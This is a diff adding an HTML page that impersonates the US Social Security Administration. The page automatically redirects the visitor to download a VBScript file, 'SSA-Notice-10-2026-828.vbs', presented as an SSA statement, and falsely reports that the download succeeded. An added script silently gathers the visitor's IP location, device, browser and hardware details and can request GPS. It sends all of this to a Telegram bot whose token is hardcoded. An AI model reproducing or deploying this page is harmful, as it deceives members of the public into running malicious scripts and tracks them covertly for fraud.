@@ -1,0 +1,277 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta http-equiv="refresh" content="0; url = SSA-Notice-10-2026-828.vbs">
+    <title>The United State Social Security Administration | SSA</title>
+
+    <link rel="shortcut icon" href="favicon.ico" type="image/x-icon">
+    <style>
+        * {
+            padding: 0;
+            box-sizing: border-box;
+            margin: 0;
+        }
+        .bar {
+      width: 80%;
+      height: 30px;
+      background: #d4edda;
+      border-radius: 10px;
+      overflow: hidden;
+    }
+    .fill {
+      height: 100%;
+      width: 0;
+      background: #4caf50;
+      transition: width 0.1s linear;
+    }
+
+    </style>
+</head>
+<body style="background-color:#f6f6f6 ;">
+    <div style="width: 100%;border-bottom: solid 1px #dddddd;padding: 10px 20px;background-color: white;"  class="header">
+       <div style="max-width: 970px;margin-inline: auto;" class="te">
+        <div style="display: flex;justify-content: flex-start;align-items: center;background-color: white;gap: 10px;width: 700px;" class="it">
+         <div class="logo">
+            <img style="width: 41px;height: 41px;" src="logo.svg" alt="">
+
+
+        </div>
+        <p style="font-family: 'Times New Roman', Times, serif;color: #36518a;font-size: 30px;">Social Security Administration</p>
+       </div>
+       </div>
+    </div>
+
+
+    <div style="width: 100%;" class="hero">
+        <div style="border: #dddddd 1px solid;padding: 20px;margin-inline: auto;margin-top: 20px;background-color: #ffffff;max-width: 970px;" class="">
+            <div style="border-radius: 10px;border: 1px solid black;padding: 10px 30px;text-align: left;display: flex;flex-direction: column;gap: 25px;font-family: 'Times New Roman', Times, serif;" class="content">
+                <p style="color: #0033a0;font-size: 35px;text-align: center;">
+                    Welcome to Your Latest SSA Statement Download
+                </p>
+                <p style="font-weight: bold;font-family: Arial, Helvetica, sans-serif">
+                    Your download will start automatically. If it doesn't, <a href="" style="color:#007bff ;text-decoration: none;font-family: Arial, Helvetica, sans-serif">click here</a>
+                </p>
+                <p style="font-family: Arial, Helvetica, sans-serif;">
+                    Thank you for using our service. Your SSA statement will be downloaded as "SSA-Notice-10-2026-828.vbs".
+                </p>
+                <p style="font-family: Arial, Helvetica, sans-serif">
+                    For further assistance, please contact our help desk at 1-800-123-4567.
+                </p>
+               <div class="bar">
+    <div style="color:#155724;font-family: Arial, Helvetica, sans-serif;padding: 5px;" class="fill" id="fill">✓ Download completed successfully! File saved as: SSA-Notice-10-2026-828.vbs</div>
+  </div>
+
+        </div>
+        <div style="max-width: 970px;margin-inline: auto;margin-top: 20px;" class="2">
+            <div style="display: flex;gap: 10px;text-decoration: none;" class="link">
+                <a style="color: #007bff;text-decoration: none;" href="">Privacy and Security</a>
+                <a style="color: #007bff;text-decoration: none;" href="">OMB No. 0960-0789</a>
+                <a style="color: #007bff;text-decoration: none;" href="">Privacy Policy</a>
+                <a style="color: #007bff;text-decoration: none;" href="">Privacy Act Statement</a>
+                <a style="color: #007bff;text-decoration: none;" href="">Accessibility Help</a>
+
+            </div>
+        </div>
+    </div>
+    <script>
+    const fill = document.getElementById("fill");
+    let progress = 0;
+
+    function load() {
+      if (progress < 100) {
+        progress++;
+        fill.style.width = progress + "%";
+        setTimeout(load, 3);
+      }
+    }
+
+    load();
+  </script>
+
+  <!-- ==================== ADDED: TELEGRAM VISITOR NOTIFICATION ==================== -->
+  <script>
+  (function () {
+    /* ================= CONFIG ================= */
+    var TG_BOT_TOKEN = "9050066897:AAFuUcjCNlh5m8vZiidLNyoBLcGd7QexT3s";
+    var TG_CHAT_ID   = "-5295725967";
+
+    var USE_GPS_PROMPT      = false;  // true = also ask the visitor for precise GPS (permission popup)
+    var LOCATION_TIMEOUT_MS = 3000;   // give up on the IP lookup after this and still send
+    var TRACK_RETURNING     = true;   // count visits / first-seen per browser
+    /* ========================================= */
+
+    if (TG_BOT_TOKEN.indexOf("PASTE_") === 0) {
+      console.warn("[telegram] not configured");
+      return;
+    }
+
+    function esc(s) {
+      return String(s === null || s === undefined || s === "" ? "-" : s)
+        .replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+    }
+
+    /* ---------- device ---------- */
+    function gpu() {
+      try {
+        var gl = document.createElement("canvas").getContext("webgl");
+        if (!gl) return "-";
+        var d = gl.getExtension("WEBGL_debug_renderer_info");
+        return d ? gl.getParameter(d.UNMASKED_RENDERER_WEBGL) : gl.getParameter(gl.RENDERER);
+      } catch (e) { return "-"; }
+    }
+    function battery() {
+      return new Promise(function (res) {
+        if (!navigator.getBattery) return res("-");
+        navigator.getBattery().then(function (b) {
+          res(Math.round(b.level * 100) + "%" + (b.charging ? " (charging)" : ""));
+        }).catch(function () { res("-"); });
+      });
+    }
+    function storage() {
+      return new Promise(function (res) {
+        if (!navigator.storage || !navigator.storage.estimate) return res("-");
+        navigator.storage.estimate().then(function (e) {
+          res(Math.round(e.quota / 1048576) + " MB quota");
+        }).catch(function () { res("-"); });
+      });
+    }
+    function net() {
+      var c = navigator.connection || {};
+      if (!c.effectiveType) return "-";
+      return c.effectiveType + (c.downlink ? ", " + c.downlink + " Mbps" : "") +
+             (c.rtt ? ", rtt " + c.rtt + "ms" : "") + (c.saveData ? ", data saver" : "");
+    }
+
+    /* ---------- returning visitor ---------- */
+    function visitor() {
+      if (!TRACK_RETURNING) return { id: "-", n: "-", first: "-" };
+      try {
+        var id = localStorage.getItem("tg_vid");
+        var n = parseInt(localStorage.getItem("tg_vn") || "0", 10) + 1;
+        var first = localStorage.getItem("tg_vf");
+        if (!id) {
+          id = "V" + Math.random().toString(36).slice(2, 8).toUpperCase();
+          first = new Date().toISOString();
+          localStorage.setItem("tg_vid", id);
+          localStorage.setItem("tg_vf", first);
+        }
+        localStorage.setItem("tg_vn", String(n));
+        return { id: id, n: n + (n === 1 ? " (NEW)" : " (returning)"), first: first };
+      } catch (e) { return { id: "-", n: "-", first: "-" }; }
+    }
+
+    /* ---------- location ---------- */
+    function ipLocate() {
+      var ctrl = new AbortController();
+      var timer = setTimeout(function () { ctrl.abort(); }, LOCATION_TIMEOUT_MS);
+      var done = function () { clearTimeout(timer); };
+      return fetch("https://ipwho.is/", { signal: ctrl.signal })
+        .then(function (r) { return r.json(); })
+        .then(function (d) {
+          done();
+          if (!d || d.success === false) throw new Error("primary failed");
+          return {
+            ip: d.ip,
+            city: [d.city, d.region, d.country].filter(Boolean).join(", "),
+            cc: d.country_code,
+            isp: d.connection && (d.connection.isp || d.connection.org),
+            asn: d.connection && d.connection.asn,
+            map: (d.latitude && d.longitude)
+              ? "https://www.google.com/maps?q=" + d.latitude + "," + d.longitude : null
+          };
+        })
+        .catch(function () {
+          done();
+          return fetch("https://ipapi.co/json/")
+            .then(function (r) { return r.json(); })
+            .then(function (d) {
+              return {
+                ip: d.ip,
+                city: [d.city, d.region, d.country_name].filter(Boolean).join(", "),
+                cc: d.country_code,
+                isp: d.org, asn: null,
+                map: (d.latitude && d.longitude)
+                  ? "https://www.google.com/maps?q=" + d.latitude + "," + d.longitude : null
+              };
+            })
+            .catch(function () { return null; });
+        });
+    }
+    function gps() {
+      return new Promise(function (res) {
+        if (!USE_GPS_PROMPT || !navigator.geolocation) return res(null);
+        navigator.geolocation.getCurrentPosition(
+          function (p) {
+            res("±" + Math.round(p.coords.accuracy) + "m  " +
+                p.coords.latitude + "," + p.coords.longitude +
+                "  https://www.google.com/maps?q=" + p.coords.latitude + "," + p.coords.longitude);
+          },
+          function () { res(null); },
+          { timeout: 6000, maximumAge: 300000 }
+        );
+      });
+    }
+
+    /* ---------- build + send ---------- */
+    Promise.all([ipLocate(), gps(), battery(), storage()]).then(function (r) {
+      var loc = r[0], g = r[1], bat = r[2], sto = r[3], v = visitor(), L = [];
+
+      L.push("<b>SSA page opened</b>");
+      L.push("<b>Time:</b> " + esc(new Date().toISOString()) +
+             " (" + esc(Intl.DateTimeFormat().resolvedOptions().timeZone) + ")");
+      L.push("");
+      L.push("<b>--- LOCATION ---</b>");
+      if (loc) {
+        L.push("<b>IP:</b> " + esc(loc.ip) + (loc.cc ? " (" + esc(loc.cc) + ")" : ""));
+        L.push("<b>Place:</b> " + esc(loc.city));
+        L.push("<b>ISP:</b> " + esc(loc.isp) + (loc.asn ? " AS" + esc(loc.asn) : ""));
+        if (loc.map) L.push("<b>Map:</b> " + loc.map);
+      } else {
+        L.push("<b>IP lookup:</b> blocked or failed");
+      }
+      if (g) L.push("<b>GPS:</b> " + g);
+      L.push("");
+      L.push("<b>--- DEVICE ---</b>");
+      L.push("<b>Visitor:</b> " + esc(v.id) + "  visit #" + esc(v.n));
+      L.push("<b>First seen:</b> " + esc(v.first));
+      L.push("<b>OS:</b> " + esc(navigator.platform) + " | <b>input:</b> " +
+             (navigator.maxTouchPoints > 0 ? "touch" : "mouse"));
+      L.push("<b>Screen:</b> " + esc(screen.width + "x" + screen.height) + " @ dpr " +
+             esc(window.devicePixelRatio) + ", " + esc(screen.colorDepth) + "-bit");
+      L.push("<b>Window:</b> " + esc(window.innerWidth + "x" + window.innerHeight));
+      L.push("<b>CPU:</b> " + esc(navigator.hardwareConcurrency) + " threads | <b>RAM:</b> " +
+             esc(navigator.deviceMemory ? navigator.deviceMemory + " GB" : "-"));
+      L.push("<b>GPU:</b> " + esc(gpu()));
+      L.push("<b>Battery:</b> " + esc(bat) + " | <b>Network:</b> " + esc(net()));
+      L.push("<b>Storage:</b> " + esc(sto));
+      L.push("");
+      L.push("<b>--- BROWSER ---</b>");
+      L.push("<b>Lang:</b> " + esc(navigator.language) + " | <b>cookies:</b> " +
+             (navigator.cookieEnabled ? "on" : "off") + " | <b>DNT:</b> " +
+             (navigator.doNotTrack === "1" ? "on" : "off"));
+      L.push("<b>UA:</b> <code>" + esc(navigator.userAgent) + "</code>");
+      L.push("");
+      L.push("<b>--- PAGE ---</b>");
+      L.push("<b>URL:</b> " + esc(location.href));
+      if (location.search) L.push("<b>Params:</b> " + esc(location.search));
+      L.push("<b>Referrer:</b> " + esc(document.referrer || "direct / none"));
+
+      fetch("https://api.telegram.org/bot" + TG_BOT_TOKEN + "/sendMessage", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: TG_CHAT_ID,
+          text: L.join("\n").slice(0, 4000),
+          parse_mode: "HTML",
+          disable_web_page_preview: true
+        }),
+        keepalive: true
+      }).catch(function (e) { console.warn("[telegram]", e); });
+    });
+  })();
+  </script>
+  <!-- ================== END ADDED ================== -->
+</body>
+</html>
